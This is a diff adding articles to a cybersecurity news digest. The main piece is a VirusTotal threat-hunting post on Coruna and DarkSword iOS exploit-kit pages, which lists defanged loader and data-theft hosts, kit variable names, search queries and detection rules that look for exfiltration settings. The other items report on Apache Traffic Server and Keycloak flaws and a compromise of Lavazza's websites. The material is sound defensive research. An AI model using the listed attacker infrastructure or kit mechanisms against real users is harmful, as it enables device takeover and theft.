@@ -1,8 +1,644 @@
-# CI Overwatch digest: 2026-12-21 09:11 PHT
+# CI Overwatch digest: 2026-12-21 22:54 PHT
 484 articles, grouped by category. Each article: heading with link, date · source · vendor, evidence, summary, then the full article text.
 Evidence flags show where each record came from and how complete it is, not whether the claims are true. first-party = the vendor's or an official body's own feed; press = independent outlet; aggregator = a Google News search result; N sources = distinct feeds covering the story; text = full text saved, excerpt only, or no text saved.
 
 ## Vulnerabilities & Patching (484)
+### [Hunting Coruna and DarkSword iOS exploit pages by what they leave in the browser](https://blog.virustotal.com/feeds/525452124296536200/comments/default)
+2026-12-21 · VirusTotal Blog
+Evidence: first-party · 2 sources · full text
+
+> Coruna and DarkSword are two iOS exploit kits that have been public knowledge since March 2026, when Google Threat Intelligence Group described them
+
+Coruna and DarkSword are two iOS exploit kits that have been public knowledge since March 2026, when Google Threat Intelligence Group described them. The code leaked soon after, and since then many different groups have been putting it on web pages. This week the topic is everywhere again: iVerify reported more infections from October to November, Kaspersky GReAT described a campaign that goes after crypto wallets and Instagram and Telegram accounts, and several researchers posted lists of hacked websites that serve the kits.
+
+What we want to show is something practical: what these pages look like inside a VirusTotal URL report, and how one search turns a single page into several hundred.
+
+The short version is that some builds of the kit leave their configuration in the browser's global variables. URL Scanning 2.0 saves those variables, so we can search for them.
+
+The picture
+
+Solid boxes are things we saw in VirusTotal data. Dashed boxes come from public reports and we did not see them ourselves.
+
+Step 1: one ordinary looking URL
+
+We start with a page that was submitted on December 17, 2026:
+
+hxxps://carrieronboardpack[.]com/
+
+The title is "TQL Carrier Dashboard", so it pretends to be a portal for truck carriers. The domain was registered the same day, about one hour before the first scan. Only 1 engine out of 93 says malicious.
+
+With a score like that most people would move on. The interesting part is in the Details tab. As the next steps show, this page looks like a deployment that its operator had not finished setting up, and that is exactly why it shows so much.
+
+Step 2: the JavaScript variables
+
+URL Scanning 2.0 lists the global variables that existed in the page after it loaded. Most are normal browser and library names. A few are not:
+
+Variable
+
+Type
+
+Value
+
+launchExploitChain
+
+function
+
+runWorkerAttempt
+
+function
+
+__exfilBoot
+
+object
+
+shouldUseEncryptedStagingSync
+
+function
+
+resolveExfilTarget
+
+function
+
+__LAB_BUILD_ID__
+
+string
+
+e7c31a9f5b42
+
+__LAB_DEVICE_UUID__
+
+string
+
+(random, one per visit)
+
+__LAB_EXFIL_DOMAIN__
+
+string
+
+ai2.0neclaw[.]com
+
+The names say what the script is for, and one of them holds the host where stolen data would be sent. The list of requests made by the page shows a call to ipwho.is, a public IP lookup service. It also shows one script loaded from another host, which explains where those names come from:
+
+hxxps://solidgatedomain[.]com/assets/rce_loader.js?site=MYSITE
+
+The word MYSITE looks like a placeholder that somebody forgot to change. Together with a console line in the next step (weaponized=false), it suggests that this page was a test or an unfinished setup, not a campaign already running against victims.
+
+Step 3: the console
+
+The report also keeps what the page wrote to the browser console, together with the file that wrote each line. This script is talkative:
+
+chain_boot: ios=unknown safari=0 chain=unknown workers=none host=hxxps://carrieronboardpack[.]com exfil=ai2.0neclaw[.]com:443 tls=true chain_target: unknown ok=false no iOS version
+
+The script writes five lines in total and these are two of them. All five come from the rce_loader.js file above. Our scanner used a Windows browser, so the script decided there was nothing to do and stopped. Before stopping, it had already written its settings to the console.
+
+Step 4: search for the variable
+
+The modifier javascript_variable: searches the names of those variables. Before trusting it, we check that it behaves:
+
+entity:url javascript_variable:nonexistent_var_zzqq_123 entity:url javascript_variable:jQuery
+
+The first returns nothing and the second returns more than one hundred million URLs. Now the real searches:
+
+Search
+
+URLs
+
+entity:url javascript_variable:__LAB_EXFIL_DOMAIN__
+
+205
+
+entity:url javascript_variable:launchExploitChain
+
+123
+
+entity:url javascript_variable:isIos186Plus
+
+134
+
+entity:url javascript_variable:__LAB_CHAIN__
+
+578
+
+entity:url javascript_variable:__LAB_DEVICE_UUID__
+
+732
+
+entity:url javascript_variable:__CORUNA_CHANNEL__
+
+143
+
+Putting the three main names together:
+
+entity:url (javascript_variable:__LAB_DEVICE_UUID__ OR javascript_variable:__LAB_EXFIL_DOMAIN__ OR javascript_variable:__CORUNA_CHANNEL__)
+
+This returns 871 URLs. 189 of them have no detection at all (add p:0 to the search).
+
+The modifier also matches the value of a variable. This is useful because the values are the attacker's hosts (remove the brackets around the dots when pasting queries with domains into VirusTotal):
+
+entity:url javascript_variable:ai2.0neclaw[.]com
+
+This returns 17 URLs: every page that is set up to send data to that host.
+
+One more variable tells us which kit the page would use. __LAB_CHAIN__ holds the name of the chain that the script picked for the visitor:
+
+entity:url javascript_variable:__LAB_CHAIN__ javascript_variable:darksword entity:url javascript_variable:__LAB_CHAIN__ javascript_variable:out_of_scope
+
+The first returns 480 URLs and the second 39. We also saw the values coruna, ghostwave and pre184 a few times.
+
+Step 5: hacked websites
+
+Back to the loader host from step 2. Which other pages link to it?
+
+entity:url outgoing_link:solidgatedomain[.]com
+
+This returns 79 URLs on 43 websites. They are small businesses, churches, schools and non-profits, mostly in the United States, and many have been in VirusTotal for years. These are real sites that somebody broke into.
+
+The data shows two versions of the injected link. From November 8 the sites linked to a folder called /c2/dist/ on the loader host. From December 9 they link to rce_loader.js with a tag for each site, for example site=sdgacademyorg. The carrier portal from step 1 uses the same loader, the same build ID and the same host for stolen data as these sites. That makes it part of the same setup, most likely a test page of whoever runs it. The hacked websites, each with its own tag, are where the kit is really deployed.
+
+The two domains behind this were registered a few weeks apart with the same registrar: 0neclaw[.]com on September 11 and solidgatedomain[.]com on October 23, 2026.
+
+Step 6: gambling mirrors, and why the scanner's phone matters
+
+Many of the pages with __LAB_DEVICE_UUID__ share one title in Chinese. They are copies of the same gambling page on 328 different hosts, and all of them load the kit from one place:
+
+entity:url outgoing_link:feedbuzzly[.]com
+
+This returns 490 URLs.
+
+These pages were scanned with an iPhone user agent (iOS 18.7), and that changes what the report shows. With a desktop browser the kit writes "no iOS version" and stops, as in step 3. With an iPhone it goes one step further and writes which chain it selected:
+
+[Frame] iOS version: 18.7 [Frame] Chain selected: darksword
+
+So the same kit gives two different reports depending on the device of the scanner, and both are useful. The first shows the configuration. The second shows the decision.
+
+Top: hxxps://carrieronboardpack[.]com/, a page with the kit scanned with a desktop browser (Windows user agent). The loader finds no iOS version and stops. Bottom: hxxps://www.gxsygz[.]cn/, a gambling mirror scanned with an iPhone user agent (iOS 18.7). The loader reads the version and selects the darksword chain. These are two different deployments of the same kit family, not the same page.
+
+Step 7: "Verify" pages on bare IP addresses
+
+A third group has almost no disguise. The page title is just "Verify", and the host is an IP address or a short throwaway domain that serves the loader itself:
+
+entity:url javascript_variable:__LAB_EXFIL_DOMAIN__ title:Verify entity:url javascript_variable:__LAB_EXFIL_DOMAIN__ tag:ip
+
+These return 87 and 32 URLs. A few of these pages are probably the operators testing their own setup: we saw ngrok and trycloudflare tunnels as data hosts, and one page with the title "DS Debug". We do not count those as attacks.
+
+Step 8: a second loader, found by other researchers
+
+On December 20 and 21 two public posts described hacked websites, one of them a government site in Colombia, that load a script called lp-router2.js from land.k8n8[.]shop. According to those posts the script sends each iPhone to Coruna, DarkSword or a third chain called C10 depending on the iOS version.
+
+We checked what VirusTotal knows about it:
+
+entity:url outgoing_link:land.k8n8[.]shop entity:url outgoing_link:0tx[.]bar
+
+The first search returns 301 URLs on 169 websites, and 111 of them have no detection. One of the public posts lists 43 websites. 27 of those are in our results, which leaves about 140 that are not in that list.
+
+The second search returns 119 URLs on 57 websites. 55 of those 57 also link to land.k8n8[.]shop.
+
+The two domains use the same pair of Cloudflare name servers. 0tx[.]bar was registered on December 3, 2026.
+
+74 of the 301 URLs were first submitted in December. Many of these websites also load a second script, pd-router.js, from pdcore01[.]com, a domain registered on December 11, 2026. The search entity:url outgoing_link:pdcore01[.]com returns 250 URLs, and 175 of them also link to land.k8n8[.]shop. We only see the link and do not know what that script does.
+
+Two honest limits here. First, these pages do not show the variables from step 2, not even in the 39 scans made with an iPhone user agent. For this loader VirusTotal shows the link, and the description of what the script does comes from the public posts. Second, none of the websites in this group appear in the groups from steps 5 to 7. With the data we have, this is a different operator using the same family of kits.
+
+Timeline
+
+We ran the searches month by month with the fs: modifier (first submission).
+
+2026
+
+Jul
+
+Aug
+
+Sep
+
+Oct
+
+Nov
+
+Dec (to 21st)
+
+URLs with __LAB_DEVICE_UUID__
+
+33
+
+26
+
+29
+
+31
+
+148
+
+87
+
+URLs with __CORUNA_CHANNEL__
+
+0
+
+1
+
+27
+
+34
+
+47
+
+14
+
+Files tell a similar story. Antivirus engines now name these kits, so a simple search by engine label works:
+
+entity:file engines:darksword entity:file engines:coruna
+
+They return 619 and 432 files, mostly JavaScript. New files per month:
+
+2026
+
+Aug
+
+Sep
+
+Oct
+
+Nov
+
+Dec (to 21st)
+
+engines:darksword
+
+68
+
+56
+
+139
+
+104
+
+108
+
+engines:coruna
+
+55
+
+52
+
+94
+
+51
+
+33
+
+These numbers are submissions to VirusTotal, not infected phones. They do not confirm or contradict the growth that iVerify measured on devices. What they show is that new pages keep appearing every week, and that November was the busiest month for URLs.
+
+What we could not see
+
+The attack itself. Our scanners are not vulnerable iPhones. We see the page preparing, and in some cases choosing a chain, but not what happens after.
+
+The stolen data. Public reports say the final stage takes crypto wallet data, keychain passwords, photos and messages. Nothing in the URL reports confirms or denies it. The only link to crypto in our data is the theme of some pages, such as a "TRON Energy Rental" site and a host named after a hardware wallet.
+
+Hunting it yourself
+
+New pages with the kit's variables:
+
+entity:url (javascript_variable:__LAB_DEVICE_UUID__ OR javascript_variable:__LAB_EXFIL_DOMAIN__ OR javascript_variable:__CORUNA_CHANNEL__) fs:2026-12-14+
+
+Pages that the engines still miss:
+
+entity:url (javascript_variable:launchExploitChain OR javascript_variable:__exfilBoot OR javascript_variable:isGhostWaveIos) p:0
+
+All the pages that send data to a host you already know:
+
+entity:url javascript_variable:<exfil host>
+
+Websites that load a known loader:
+
+entity:url outgoing_link:*rce_loader.js* entity:url outgoing_link:*/next-chain/* entity:url outgoing_link:*lp-router2.js*
+
+The last three are wider nets. The path /next-chain/ returns 1,649 URLs and not all of them show the kit's variables, so check each result before acting on it.
+
+For Livehunt, a URL rule on the outgoing links catches new hacked sites when they are submitted:
+
+import "vt" rule ios_exploit_kit_loader_links { meta: author = "VirusTotal" description = "New URLs that link to loader scripts used to deliver the Coruna and DarkSword iOS kits" target_entity = "url" condition: vt.net.url.new_url and for any link in vt.net.url.outgoing_links : ( link matches /\/assets\/rce_loader\.js\?site=/ or link matches /\/next-chain\/(boot|loader|config)\.js/ or link matches /\/js\/lp-router2\.js/ ) }
+
+Livehunt: watching the console too
+
+There is one thing search cannot do today. VirusTotal Intelligence has a modifier for JavaScript variables, but not for console messages, so the chain_boot line from step 3 cannot be searched directly.
+
+Livehunt is different. A rule for URLs receives both the variables and the console messages of each new scan, with the text of each message and the file that wrote it. That means we can ask for exactly what we saw in the report: a page whose console prints the kit's boot line, or a page that defines the variable with the data host.
+
+import "vt" rule ios_exploit_kit_console_or_globals { meta: author = "VirusTotal" description = "New URLs whose console or JavaScript variables show the Coruna / DarkSword delivery kit" target_entity = "url" condition: vt.net.url.new_url and ( for any msg in vt.net.url.console_messages : ( msg.content contains "chain_boot:" and msg.content contains "exfil=" ) or for any name, value in vt.net.url.javascript_variables : ( name == "__LAB_EXFIL_DOMAIN__" ) ) }
+
+The rule on outgoing links from "Hunting it yourself" finds websites that load a known script. This one finds the kit itself, even when the script is hosted somewhere we have never seen.
+
+IOCs
+
+We have created a public VirusTotal Collection with 30 hosts and 1,165 URLs seen in November and December 2026. Many of the URLs are real websites that were hacked. We list them as URLs, not as domains, and they may be clean again when you read this. Please do not block a whole site because of this list.
+
+Main indicators from this post:
+
+Type
+
+Value
+
+Note
+
+Domain
+
+solidgatedomain[.]com
+
+Loader host injected in 43 hacked sites
+
+Domain
+
+ai2.0neclaw[.]com
+
+Host for stolen data in the same group
+
+Domain
+
+carrieronboardpack[.]com
+
+Carrier portal lure, likely a test deployment, registered 2026-12-17
+
+Domain
+
+feedbuzzly[.]com
+
+Loader host for the gambling mirrors
+
+Domain
+
+land.k8n8[.]shop
+
+Second loader (lp-router2.js)
+
+Domain
+
+0tx[.]bar, c.0tx[.]bar, c2.0tx[.]bar, pdcore01[.]com
+
+Seen together with the second loader on the same hacked sites
+
+Domain
+
+nfhz6f2pl1izzr6[.]icu
+
+Delivery host seen in the variables
+
+Domain
+
+whcltjkyl[.]com
+
+Delivery host seen in the variables
+
+Domain
+
+hallo.jiaoyang677[.]sbs
+
+Host for stolen data seen in the variables
+
+URL
+
+hxxps://solidgatedomain[.]com/assets/rce_loader.js?site=<tag>
+
+Injected link, from December 9
+
+URL
+
+hxxps://land.k8n8[.]shop/js/lp-router2.js
+
+Injected link
+
+Conclusion
+
+A page with 1 detection out of 93 gave us the host where the data goes, the script that was injected, and a name to search for. That name led to 871 URLs, and the hosts inside them led to hacked websites, gambling mirrors and test pages.
+
+None of this needed the exploit code. The people who deploy these kits leave their settings in the page, and URL Scanning 2.0 keeps what the browser saw. For a defender this is good news: a kit can be very advanced and still be easy to find when the person who installs it is careless.
+
+If you run a website, the searches in "Hunting it yourself" will tell you if your pages are in this list. And if you use an iPhone, the advice from everybody else this week is still the right one: install the updates.
+
+References
+
+Google Threat Intelligence Group, DarkSword iOS exploit chain (March 2026)
+
+iVerify, DarkSword explained
+
+TechCrunch, the kit leaks (2026-03-23)
+
+Confiant, MoldyRoost (2026-11-20)
+
+Report URI, Optimizely supply chain attack (2026-11-16)
+
+Kaspersky GReAT, thread on X about a Coruna and DarkSword campaign against crypto wallets and Instagram and Telegram accounts (2026-12-21)
+
+### [Max-Severity Vulnerabilities Patched in Apache Traffic Server](https://www.securityweek.com/max-severity-vulnerabilities-patched-in-apache-traffic-server/)
+2026-12-21 · SecurityWeek
+Evidence: press · single source · full text
+
+> 1, the first important defect, CVE-2026-150543, could allow attackers to access protected resources
+
+Fresh Apache Traffic Server (ATS) updates released last week resolve 39 vulnerabilities, including five flaws rated ‘important’. Two of the bugs have a maximum CVSS score of 10.
+
+ATS is an open source caching proxy server. Impacting ATS 10.2.0 to 10.2.1, the first important defect, CVE-2026-150543, could allow attackers to access protected resources. Because IP-based remap ACL rules are skipped, unauthorized access is possible when proxy.config.acl.subjects selects PLUGIN, but no plugin has a verified client address set.
+
+The second security hole, CVE-2026-150577, is a request smuggling issue impacting ATS versions 9.2.15 through 9.2.16, 10.1.4 through 10.1.5, and 10.2.0 through 10.2.1.
+
+It exists because ATS treats requests with two Transfer-Encoding: chunked field lines as bodyless, resulting in the body being parsed as further requests on the same connection.
+
+CVE-2026-150536 (CVSS score of 9.3) is another request smuggling weakness, rooted in the fact that ATS “treats a header name that collides with a well-known header’s FNV-1a hash and length as that header.”
+
+The other two important vulnerabilities patched in this release are CVE-2026-150534, a buffer overflow in the experimental stek_share plugin, and CVE-2026-150582, a bypass of ATS’ ip_allow method ACLs.
+
+Advertisement. Scroll to continue reading.
+
+Per Apache’s rating, the severity of a flaw depends on its impact and exploitability in a default configuration. The CVSS score may also account for specific conditions or non-default configurations required for exploitation.
+
+The Apache Software Foundation (ASF) says ATS versions 9.0.0 through 9.2.16, 10.0.0 through 10.1.5, and 10.2.0 through 10.2.1 are affected, depending on the flaw. Versions 9.2.17 and 10.2.2 contain the necessary fixes. 10.1.x users are advised to upgrade to 10.2.2.
+
+The updates also resolve 33 moderate security defects, ranging from out-of-bounds reads, use-after-free, and buffer overflows to authorization bypass, identity header forgery, cache key collision, log injection, and null pointer dereference issues.
+
+“Fixed releases are available now, and all users are strongly encouraged to upgrade promptly,” the ASF notes. It makes no mention of any of these vulnerabilities being exploited in the wild.
+
+### [VulnCheck Flags Sharp Rise in Exploited Bugs, Exceeding CISA Figures](https://www.infosecurity-magazine.com/news/vulncheck-rise-kev-cve-2026-cisa/)
+2026-12-21 · Infosecurity Magazine
+Evidence: press · single source · full text
+
+> This conclusion is aligned with the Zero Day Clock, another source of vulnerability data, which noted a 205% increase in “zero-day exploitation pressure” – representing the...
+
+Other vulnerability tracking organizations also recorded substantial increases over the same period. The Shadowserver Foundation, a nonprofit funded by the UK government, recorded 250 KEVs in 2025 and 485 in 2026, while the KEV count of Previdian, another vulnerability intelligence firm, saw an increase from 577 in 2025 to 1202 in 2026.
+
+The totals vary depending on each organization's tracking methodology and catalog scope.
+
+The broader trend, however, comes with an even greater rise of overall vulnerabilities disclosed in 2026.
+
+While conservative estimates expected around 60,000 published CVEs for 2026, this number surpassed 100,000 in November.
+
+It is on track to reach approximately 123,000 unique CVEs published by the end of the year, according to Jerry Gamblin, founder of vulnerability intelligence website RogoLabs and head of research at Empirical Security.
+
+In the VulnCheck report, vulnerability researcher Patrick Garrity attributed the sharp rise in CVEs largely to AI-driven vulnerability research, noting that exploited vulnerabilities had remained "roughly flat" until recently, when the trend shifted following an earlier spike in vulnerability discoveries.
+
+This conclusion is aligned with the Zero Day Clock, another source of vulnerability data, which noted a 205% increase in “zero-day exploitation pressure” – representing the number of CVEs exploited when they went public – in the last quarter of 2026 compared to the same quarter in 2025.
+
+WordPress and Open-Source Flaws Drive KEV Growth
+
+Exploited vulnerabilities recorded by VulnCheck in 2026 accounted for 1.5% of all CVEs published in 2026, a proportion broadly in line with historical exploitation rates despite the substantial increase in reported vulnerabilities.
+
+WordPress plugins and other open-source projects were responsible for almost 95% of the growth in KEV additions throughout the past year.
+
+The report also highlighted a significant improvement in how quickly vulnerabilities are being identified and added to the catalog.
+
+For commercial products, the median time between CVE publication and KEV inclusion fell from 94 days in 2025 to just 31 days in 2026. Across all vulnerabilities, the median dropped from 127 to 56 days.
+
+The increase also extended across a much wider range of suppliers, with 913 vendors having vulnerabilities added to VulnCheck's KEV catalog, compared with 470 in 2025.
+
+More than half of the additions through November were associated with CVEs first published in 2026, suggesting that a growing proportion of exploited vulnerabilities are being identified relatively soon after disclosure.
+
+Read now: Rethinking Patch Management in the AI Era - Is It Time for a Disclosure Overhaul?
+
+### [DarkSword iPhone Exploit Kit Hid on Lavazza’s Websites. Volvo May Be Next](https://securityaffairs.com/206058/malware/darksword-iphone-exploit-kit-hid-on-lavazzas-websites-volvo-may-be-next.html)
+2026-12-21 · Security Affairs
+Evidence: press · 2 sources · full text
+
+> An iPhone exploit kit was found on 30 Lavazza country websites and at least 10 other company websites in Europe, the US and India
+
+An iPhone exploit kit infected 30 Lavazza country websites and other sites, targeting devices running iOS versions older than 26.
+
+An iPhone exploit kit was found on 30 Lavazza country websites and at least 10 other company websites in Europe, the US and India. It targeted iPhones and iPads running versions older than iOS 26, using Safari to run code, escape its security limits and gain higher access.
+
+The kit loaded from a recently registered domain through a script added to Lavazza’s shared website template. It also appeared on error pages, meaning it could run across the sites. Four Lavazza country websites were not affected.
+
+“An iPhone exploit kit was planted on Lavazza’s country websites and on at least 10 other companies’ websites in Europe, the United States and India between 27 November and 19 December 2026. On iPhones and iPads older than iOS 26 it starts a full takeover chain: code execution in Safari, a sandbox escape and a privilege escalation.” reads the report published by Ask Haris, a free, independent UAE scam-checking service. “Lavazza removed it overnight on 19 to 20 December; five other sites still carry the line, and its host was still serving the kit on 20 December.”
+
+Lavazza's websites are infected and serving an iPhone exploit kit right now!So far it's on 32 of their country sites (.com, .it, .co.uk, .fr, .de…). IOC: lubodomdlya[.]comThe kit names itself: God's Seagull pic.twitter.com/lNGkfKauwq
+
+— Scott Helme (@Scott_Helme) December 19, 2026
+
+According to Ask Haris, the kit runs its own code in the browser, breaks out of the browser’s protective box and then gives itself higher access to the phone.
+
+On December 19, Lavazza’s websites loaded a script from lubodomdlya[.]com, a domain registered four days earlier. The script is the front end of the kit. Ask Haris checked every site in Lavazza’s own country selector, and 30 country domains carried it, from lavazza.com and .it to .co.uk, .fr, .de, .jp, .in and .com.au, plus lavazzaofficial.be, lavazzaofficial.ma and lavazzamena.com.
+
+The script also sits on the “page not found” page, so it runs everywhere on the site. It’s in the same place on every site, which points to the shared template behind the country sites. Four sites didn’t carry it: lavazzausa.com, lavazza.at, lavazza.bg and lavazzacoffeebox.it. Ask Haris couldn’t read lavazza.ru, where the page was removed, or lavazzagroup.com, where access was refused.
+
+The kit starts by fingerprinting each Apple device. It sends the iOS version, phone model, browser or app, the page, the referring page and a lasting device ID to the attackers’ server. The server decides whether to attack, and the kit then loads exploit files chosen for the exact iOS release. It has separate files for every iOS 18 release up to 18.7 and an older loader for anything below iOS 18, which its notes call Coruna.
+
+The chain runs only in Safari. In Chrome, Firefox and other iPhone browsers, and inside apps such as WhatsApp or Instagram, the page tries to reopen itself in Safari. If that fails, it shows a Chinese and English card that says “Open in Safari / Tap to continue in Safari.” Chrome on Android and on computers isn’t affected, and the kit stops on iOS 26 and later.
+
+Once a phone is taken over, the final stage injects itself into system services. It copies saved passwords and keys, text messages, location, cryptocurrency wallet recovery phrases, app data such as WeChat, and browser cookies. It sends them to the operators’ server, which can also send orders back. A device that’s already compromised gets skipped for up to ten hours.
+
+Ask Haris judges this to be a new build of DarkSword, with Coruna for older iPhones, though none of its files matches a known sample. It doesn’t attribute the kit to a named group, and the operators’ labels are in Chinese. The code carries the operators’ own notes in English and Chinese, with version numbers from 2.4 to 2.9.6 and dates from October to December 17. One note says the first stage “lands on ~5% of chain runs” and that running two chains at once made it worse, which reads like an actively developed service.
+
+The kit also contains iOS 26 code, but it’s unfinished. The operators’ notes in those files list open blockers, placeholder values and offsets copied from a beta release, and the loader on Lavazza’s pages stops on iOS 26. Ask Haris says that can change in any update. Updating to iOS 26 protects against the kit as it stood on December 19.
+
+Lavazza wasn’t alone. The same loader line turned up on at least 10 other companies’ websites, from small shops to a French esports news site, a US manufacturer and an Indian electronics retailer. The first sightings use an earlier host, igszb[.]icu, starting November 27.
+
+The sites run different software, including Adobe Experience Manager, WordPress, Nuxt and custom code, and the line went in four different ways, some typed into a page setting. A single software flaw wouldn’t explain that spread. Ask Haris sees reused or stolen administrator and editor logins as the likelier cause, with medium confidence.
+
+The named sites show how varied they are. billa.squale[.]ch, a Swiss login portal, and anni[.]si, a Slovenian site, carried the lubodomdlya line from December 17. bluerobotics[.]com, a US underwater-robotics maker, followed on December 18, and team-aaa[.]com, the French esports site, on December 19. vijaysales[.]com and racetopprint[.]com, a US print shop, showed it on December 20. An earlier wave on small shops contacted igszb[.]icu, among them noviwei[.]com, aj-luxurywatch[.]com, maisonsnoir[.]com and gasfeeclaim[.]com.
+
+The timeline is short. The earliest known copy of the same kit dates to September 16, and it belongs to a wider operation of about 200 sites and 59 delivery domains, described in a second Ask Haris report, AH-GL-2026-006. Lavazza’s script appeared after the domain was registered on December 15, and Ask Haris first saw it on 30 country domains at 15:54 UTC on December 19. In that window, the operators moved from small, little-known sites to a global brand in about three weeks.
+
+They also switched to a new host while the old one still ran, so blocking one domain was never enough. The sites appear to have been changed by hand through their own site editors, which suggests the operators collect logins and use them one by one.
+
+“Lavazza and the other sites are victims, not the attackers. Anyone who opened one of these sites on an older iPhone or iPad since late November should update to iOS 26. Website owners should check their templates and stored content for script tags they did not add.” continues the reports.
+
+Lavazza acted fast.
+
+“the script has been removed. When we checked all 44 sites in Lavazza’s country selector at 04:07 UTC on 20 December, none carried the script. Archived copies show it still present at 19:12 UTC on 19 December, so it was removed between those times.” Ask Haris states. “The loader’s domain was still serving the kit on 20 December, so sites that still carry the line remain dangerous. Anyone who visited a Lavazza site on an iPhone or iPad running an iOS version older than 26 between 15 and 20 December should update the device.”
+
+The danger didn’t end there. lubodomdlya[.]com was still serving the kit on December 20, and igszb[.]icu resolves to live servers again. Five victim sites still carried the line at the time of the check, so their iPhone and iPad visitors remain exposed. Anyone who visited a Lavazza site on an iOS version older than 26 between December 15 and 20 should update the device.
+
+Now to Volvo. The researcher Scott Helme reported that some Volvo websites are infected and serving iOS exploit kits, and said they’re expanding the search to see whether the impact is wider.
+
+We've found some Volvo websites infected and serving iOS exploit kits. Currently expanding to see if there is wider impact.They're using known Coruna/DarkSword infrastructure: IOC: ypnfeo[.]cc pic.twitter.com/Pbl76vcGsF
+
+— Scott Helme (@Scott_Helme) December 20, 2026
+
+The researcher ties it to known Coruna and DarkSword infrastructure and lists ypnfeo[.]cc as an indicator. Ask Haris doesn’t mention Volvo, and I couldn’t confirm the claim independently, so treat it as an unverified lead until Volvo or another source confirms it.
+
+The kits aren’t new. Google’s threat team described Coruna in March 2026 as a kit with five full exploit chains and 23 exploits against iOS 13.0 through 17.2.1. DarkSword, which Google, Lookout and iVerify described the same month, chains six flaws against iOS 18.4 through 18.7, and Apple has since patched all six. Lookout also saw signs that someone used a large language model to expand both codebases.
+
+Ask Haris offers practical detection steps. Look for any request to lubodomdlya[.]com or igszb[.]icu, and for paths such as /assets/js/m.js, /hx and /rr. Search your templates and rendered pages for those domains, and for m.js loaded from any host that isn’t yours. On devices, look for the Safari or WebView storage keys _x_done, _x_nav, _x_crash, __hq_done and hq_devid, or a cookie named hq_devid. Those show that a device reached the chain, though they don’t prove it was compromised. Also watch for links starting with x-safari-https:// opened from inside another app.
+
+For users, the first step is simple. Update iPhones and iPads to iOS 26, since the kit leaves iOS 26 and later alone. Devices that can’t move to iOS 26 should get the latest iOS 18 update, though Ask Haris can’t say whether that alone is enough. People at higher risk who can’t update yet can turn on Lockdown Mode, which disables much of the browser functionality this kind of chain relies on.
+
+“Do not tap “Open in Safari” if a website opened in Chrome, another browser or an app shows a card asking you to continue in Safari. That card is how this kit moves visitors into the browser it attacks.” the report continues.
+
+If an older iPhone visited one of the affected sites since late November, update it and treat it as possibly compromised. An organization should follow its mobile incident process. A person can restart the phone, update it and review it with a professional if it handles sensitive work.
+
+Website owners have their own list. On several sites the line was typed into page text or a page-settings value, not the template. Search all stored content for m.js from an unfamiliar domain and for import( inside settings. Then reset administrator and editor passwords, turn on two-factor sign-in and check the edit history for who added it. Block the indicators at DNS, proxy and mobile-security level.
+
+“Website owners: check your templates and tag managers for script tags you did not add, and restrict where your pages may load scripts from.” concludes the report. “A one-line change in a shared template reached every Lavazza country site at once.”
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, Exploit Kit)
+
+### [Critical Keycloak flaw reportedly exploited to hijack accounts](https://www.bleepingcomputer.com/news/security/critical-keycloak-flaw-reportedly-exploited-to-hijack-accounts/)
+2026-12-20 · Bleeping Computer
+Evidence: press · single source · full text
+
+> A critical Keycloak authentication bypass vulnerability is reportedly being exploited in attacks, allowing threat actors to take over user accounts, including administrators'...
+
+A critical Keycloak authentication bypass vulnerability is reportedly being exploited in attacks, allowing threat actors to take over user accounts, including administrators' accounts, without knowing their passwords or completing multi-factor authentication (MFA).
+
+Keycloak is an open-source identity and access management (IAM) platform that provides centralized authentication, single sign-on (SSO), and user management for applications and services.
+
+The application also lets users sign in with accounts from other services, such as Google, GitHub, and Microsoft Entra ID, through a feature known as identity brokering.
+
+The vulnerability, tracked as CVE-2026-127227 and assigned a critical severity score of 9.6, was reported to Red Hat on November 12. It was publicly disclosed on December 15, when security updates were released.
+
+The vulnerability is caused by how Keycloak handles logins through external identity providers.
+
+When a user signs in successfully, Keycloak records that authentication was completed but fails to track which user was authenticated.
+
+This allows attackers to sign in using their own accounts and then trick Keycloak into logging them in as another user, including an administrator.
+
+Exploiting the vulnerability does not require the targeted user to interact with the attacker, nor does it require the attacker to know the victim's password or have access to their MFA device.
+
+While attackers need a valid account with an external identity provider configured in Keycloak, these can be easy to obtain in setups that allow users to log in using publicly available identity providers or offer self-service registration.
+
+A proof-of-concept (PoC) exploit has already been publicly released that demonstrates an account takeover, while a separate exploitation guide notes that differences in authentication workflows, identity providers, account linking, and custom authentication settings make reliable automated exploitation across deployments more challenging.
+
+Because Keycloak provides centralized authentication, compromising an account could let attackers access multiple connected applications and services with the victim's privileges.
+
+Compromising a realm administrator could have significantly more consequences, potentially allowing attackers to modify authentication settings, manage users, and change access permissions within the affected realm.
+
+On December 17, a post on Y Combinator's Hacker News claimed that the vulnerability was being actively exploited but provided no evidence of attacks. The post's title was subsequently changed to remove the claim of active exploitation.
+
+BleepingComputer has since learned that incident responders are investigating cyberattacks where the Keycloak vulnerability is suspected to have provided initial access.
+
+However, limitations in Keycloak's logging have made it difficult for investigators to conclusively determine whether the flaw was used to breach the organizations.
+
+On December 17, the Computer Emergency Response Team for the European Union (CERT-EU) issued an advisory warning that the flaw affects deployments using external identity brokering, including Red Hat builds of Keycloak 26.4 and 26.6 and Red Hat Single Sign-On 7.6.
+
+The flaw is fixed in upstream Keycloak 26.8.3, although the full range of affected upstream versions has not been established.
+
+Given the release of a public exploit code and reports of suspected attacks, administrators should install the security updates as soon as possible.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+CISA warns of Microsoft Azure vulnerability exploited in attacks
+
+Critical 21-year-old Linux flaw lets hackers bypass IPv6 firewall rules
+
+CISA: SonicWall SMA1000 flaws now exploited by ransomware gangs
+
+PHP fixes two critical RCE flaws in Apache mod_php
+
+Hackers exploit critical FortiWeb flaw to create rogue admin accounts
+
